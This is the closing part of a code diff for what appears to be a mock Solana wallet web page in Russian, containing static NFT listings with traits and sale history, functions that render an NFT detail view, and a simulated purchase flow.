+      {type:'Глаз',val:'Красное безумие',rarity:'3.4%'},
+      {type:'Рот',val:'Большой укус',rarity:'7.8%'},
+      {type:'Шипы',val:'3 шипа',rarity:'14.1%'},
+      {type:'Хвост',val:'Завитой',rarity:'9.2%'}
+    ],
+    sales:[
+      {date:'11 авг 2025',price:'16.0 SOL',buyer:'4hRk...nB5w'},
+      {date:'29 июл 2025',price:'13.5 SOL',buyer:'8wFj...pC1x'},
+      {date:'17 июл 2025',price:'12.0 SOL',buyer:'1dTm...aE6y'}
+    ]
+  },
+  {
+    name:'SMB Gen2 #5504',coll:'SMB Gen2',rank:'#2,187 из 5,000',
+    price:11,priceUsd:1819,
+    stats:[{v:'$892K',l:'Объём'},{v:'5,000',l:'NFT'},{v:'2,108',l:'Владельцев'}],
+    traits:[
+      {type:'Фон',val:'Космос',rarity:'6.2%'},
+      {type:'Мех',val:'Карамельный',rarity:'14.7%'},
+      {type:'Глаза',val:'Карие',rarity:'19.4%'},
+      {type:'Шапка',val:'Фиолетовая кепка',rarity:'4.1%'},
+      {type:'Рот',val:'Счастливая улыбка',rarity:'8.3%'},
+      {type:'Серёжка',val:'Нет',rarity:'31.2%'}
+    ],
+    sales:[
+      {date:'13 авг 2025',price:'11.8 SOL',buyer:'2kWp...zN3v'},
+      {date:'01 авг 2025',price:'10.2 SOL',buyer:'9vQs...jL8r'},
+      {date:'19 июл 2025',price:'9.5 SOL',buyer:'5cXh...tM2q'}
+    ]
+  }
+];
+
+var _activeNft=0;
+
+function openNft(idx){
+  _activeNft=idx;
+  var n=NFT_DATA[idx];
+  document.getElementById('nftDetailName').textContent=n.name;
+  document.getElementById('nftDetailColl').textContent=n.coll;
+  document.getElementById('nftDetailRank').textContent='Ранг '+n.rank;
+  document.getElementById('nftDetailPrice').textContent=n.price+' SOL';
+  document.getElementById('nftDetailPriceUsd').textContent='≈ $'+n.priceUsd.toLocaleString();
+  // copy art SVG from card into detail
+  var cards=document.querySelectorAll('.nft-card .nft-img svg');
+  var artWrap=document.getElementById('nftDetailArt');
+  artWrap.innerHTML='';
+  if(cards[idx]){
+    var clone=cards[idx].cloneNode(true);
+    clone.setAttribute('width','100%');
+    clone.setAttribute('height','100%');
+    clone.style.cssText='width:100%;height:100%;display:block;max-height:340px';
+    artWrap.appendChild(clone);
+  }
+  // stats
+  var sg=document.getElementById('nftStatsGrid');
+  sg.innerHTML=n.stats.map(function(s){
+    return '<div class="nft-stat"><div class="nft-stat-val">'+s.v+'</div><div class="nft-stat-lbl">'+s.l+'</div></div>';
+  }).join('');
+  // traits
+  var tg=document.getElementById('nftTraitGrid');
+  tg.innerHTML=n.traits.map(function(t){
+    return '<div class="nft-trait">'+
+      '<div class="nft-trait-type">'+t.type+'</div>'+
+      '<div class="nft-trait-val">'+t.val+'</div>'+
+      '<div class="nft-trait-rarity">'+t.rarity+' имеют это</div>'+
+      '</div>';
+  }).join('');
+  // sales
+  var sh=document.getElementById('nftSalesHistory');
+  sh.innerHTML=n.sales.map(function(s,i){
+    return '<div style="display:flex;align-items:center;justify-content:space-between;padding:10px 0;'+(i?'border-top:1px solid #F2F2F7':'')+'">'+
+      '<div>'+
+        '<div style="font-size:13px;font-weight:600;color:#1C1C1E">'+s.price+'</div>'+
+        '<div style="font-size:11px;color:#8A8A8E;margin-top:1px">'+s.date+'</div>'+
+      '</div>'+
+      '<div style="font-size:12px;color:#8A8A8E;font-family:monospace">'+s.buyer+'</div>'+
+      '</div>';
+  }).join('');
+  goTo('sNftDetail');
+}
+
+function doNftBuy(){
+  var n=NFT_DATA[_activeNft];
+  showTx('Покупка '+n.name+'...', function(){
+    showToast('NFT куплен! '+n.name+' добавлен в портфолио');
+    goTo('sDiscover');
+  });
+}
+
+// ── init — if wallet already exists for this device, skip setup and go straight to s4 ──
+document.getElementById('solAddr').textContent=solAddr;
+document.getElementById('usdtAddrSuccess').textContent=usdtAddr;
+if(LS_KEY && localStorage.getItem(LS_KEY)){
+  openWallet();
+}
+</script>
+</body>
+</html>
